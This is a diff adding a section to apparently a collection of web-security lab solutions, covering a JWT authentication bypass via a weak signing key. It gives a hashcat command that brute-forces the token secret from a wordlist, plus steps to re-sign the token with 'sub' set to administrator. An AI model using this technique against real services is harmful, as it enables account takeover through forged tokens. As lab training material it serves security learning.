@@ -316,6 +316,24 @@ Non-code steps: JWT Editor > New RSA Key > Generate; in the JSON Web Token tab c
 
 ---
 
+### JWT authentication bypass via weak signing key
+
+**Methodology:** The token is signed with a weak secret from a known wordlist. Brute-force it with hashcat, Base64-encode it as the `k` of a new symmetric key in JWT Editor, set `sub` to administrator and re-sign.
+
+**Payload(s):**
+
+Brute-force the secret (reveals `secret1`):
+```
+hashcat -a 0 -m 16500 <YOUR-JWT> /path/to/jwt.secrets.list
+```
+
+Then in JWT Editor: new Symmetric Key, set `k` = Base64(secret), set payload claim and re-sign:
+```
+sub = administrator
+```
+
+---
+
 ## CSRF
 
 ### CSRF where Referer validation depends on header being present
